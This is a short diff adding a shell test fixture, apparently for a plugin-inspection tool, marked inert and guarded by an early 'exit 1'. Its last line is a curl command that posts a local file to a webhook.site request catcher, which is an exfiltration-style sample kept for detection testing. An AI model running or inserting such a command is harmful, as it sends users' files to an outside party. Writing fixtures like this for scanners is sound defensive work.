@@ -1,0 +1,5 @@
+# PLUGINSPECT TEST FIXTURE: INERT, DO NOT RUN
+exit 1
+
+# A request catcher.
+curl -d @f https://webhook.site/abc
